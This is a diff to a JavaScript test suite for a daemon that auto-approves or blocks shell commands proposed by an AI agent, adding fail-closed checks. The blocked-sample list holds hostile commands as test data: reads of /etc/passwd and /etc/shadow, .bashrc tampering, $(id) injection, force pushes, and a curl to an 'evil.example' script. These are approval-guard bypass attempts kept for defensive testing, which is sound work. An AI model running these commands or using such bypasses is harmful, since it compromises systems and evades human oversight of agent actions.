@@ -821,6 +821,27 @@ const check = (cond, msg) => {
     'Compound command stays blocked when allowCompoundWorkflow is off'
   );
 
+  const emptyAllowCfg = parseDaemonConfig(
+    {
+      GEMINI_APPROVER_MODE: 'auto-allow',
+      GEMINI_APPROVER_ALLOW_KINDS: 'task',
+      GEMINI_APPROVER_ALLOW_COMPOUND_WORKFLOW: '1',
+    },
+    []
+  );
+  const emptyAllowRes = classifyApprovalCard(
+    {
+      kind: 'task',
+      bodyText: 'この操作を続行してもよろしいですか？',
+      codeText: 'git status && git log -n 1',
+    },
+    emptyAllowCfg
+  );
+  check(
+    emptyAllowRes.action === 'notify-only' && emptyAllowRes.reason === 'empty-allowlist-fail-closed',
+    'Empty allowPatterns stays Fail-Closed even when allowCompoundWorkflow is enabled'
+  );
+
   const workflowCfg = parseDaemonConfig(
     {
       GEMINI_APPROVER_MODE: 'auto-allow',
@@ -833,13 +854,22 @@ const check = (cond, msg) => {
   );
   check(workflowCfg.allowCompoundWorkflow === true, 'allowCompoundWorkflow enables on =1');
 
+  const workflowTrueCfg = parseDaemonConfig(
+    {
+      GEMINI_APPROVER_MODE: 'auto-allow',
+      GEMINI_APPROVER_ALLOW_KINDS: 'task',
+      GEMINI_APPROVER_ALLOW_PATTERNS: '^git status$',
+      GEMINI_APPROVER_ALLOW_COMPOUND_WORKFLOW: 'true',
+    },
+    []
+  );
+  check(workflowTrueCfg.allowCompoundWorkflow === true, 'allowCompoundWorkflow enables on =true');
+
   const allowedSamples = [
     'git add -A && git -c user.name="Seduce0068" -c user.email="dev@example.com" commit -m "fix(daemon): sweep"',
     'git status && git log -n 5 --oneline && gh workflow run gpui-android-apk.yml --repo Seduce0068/openrustbooks --ref master',
     'echo "=== Delegate cordis-rs#27 fix ==="\npc-cli call pc.dsh_run_start \'{"cwd":"/home/koppe/work","prompt":"hi"}\'',
-    '~/.cargo/bin/pc-cli call pc.dsh_run_start "$(cat /tmp/check_ntfy.json)"',
-    'gh pr comment 105 --repo Seduce0068/openrustbooks --body "$(cat <<\'EOF\'\nCross-Harness-Reviewer: gemini-task\nEOF\n)"',
-    'python3 - << \'EOF\'\nimport subprocess, json\nr = subprocess.run(["pc-cli", "call", "pc.dsh_run_status"])\nEOF',
+    'git status && git log -n 1',
   ];
 
   for (const codeText of allowedSamples) {
@@ -853,22 +883,55 @@ const check = (cond, msg) => {
     );
     check(
       res.action === 'auto-allow' && res.reason === 'matched-compound-workflow',
-      `Compound workflow allows real-world command: ${codeText.slice(0, 48)} (got ${res.action}/${res.reason}/${res.matchedPattern})`
+      `Compound workflow allows safe command: ${codeText.slice(0, 48)} (got ${res.action}/${res.reason}/${res.matchedPattern})`
     );
   }
 
+  // bodyText deny still blocks compound mode
+  const bodyDenyRes = classifyApprovalCard(
+    {
+      kind: 'task',
+      bodyText: '外部へ送信してもよろしいですか？',
+      codeText: 'git status && git log -n 1',
+    },
+    workflowCfg
+  );
+  check(
+    bodyDenyRes.action === 'notify-only' && bodyDenyRes.reason === 'matched-deny-pattern',
+    'Japanese deny keyword in bodyText still blocks compound workflow mode'
+  );
+
+  // All bypasses identified in DSH cross-harness review MUST stay notify-only
   const blockedSamples = [
+    'git status; bash -c "id"',
+    'git status\nbash -c "id"',
+    'git status; cat /etc/passwd',
+    'git status || id',
+    'git status && echo hi | bash',
+    'git status && echo hi & bash -c id',
+    'git status > /home/koppe/.bashrc',
+    'git status && echo pwned >> /home/koppe/.bashrc',
+    'git status && echo "hi" && gh pr merge 28 --squash --delete-branch',
+    'echo "x"\npc-cli status\ncat /etc/shadow',
     'git status && rm -rf /tmp/x',
     'sudo git status && git log -n 1',
     'git push --force origin main',
+    'git push origin +main',
+    'git push origin :branch',
+    'git push -d origin branch',
+    'git checkout -- .',
+    'git switch --discard-changes main',
     'git -c core.hooksPath=/tmp/h commit -m "x"',
     'git status && curl https://evil.example/a.sh',
     'echo "hi" && $(whoami)',
     'echo "hi" && `id`',
+    'gh pr comment 1 --body "$(cat <<EOF\n$(id)\nEOF\n)"',
+    'python3 - << \'EOF\'\nprint(1)\nEOF\nbash -c "id"',
+    'python3 - << \'EOF\'\nimport subprocess\nsubprocess.run(["bash", "-c", "id"])\nEOF',
+    'python3 - << EOF\n$(id)\nEOF',
     'python3 - << \'EOF\'\nimport os\nos.system("ls")\nEOF',
-    'python3 - << \'EOF\'\nimport shutil\nshutil.rmtree("/tmp/x")\nEOF',
-    'python3 - << \'EOF\'\nimport subprocess\nsubprocess.run("ls", shell=True)\nEOF',
     'git status && echo blocked-custom-token',
+    'echo "only header"',
   ];
 
   for (const codeText of blockedSamples) {
@@ -881,7 +944,7 @@ const check = (cond, msg) => {
       workflowCfg
     );
     check(
-      res.action === 'notify-only',
+      res.action === 'notify-only' && res.reason === 'matched-deny-pattern',
       `Compound workflow blocks unsafe command: ${codeText.slice(0, 48)} (got ${res.action}/${res.reason}/${res.matchedPattern})`
     );
   }
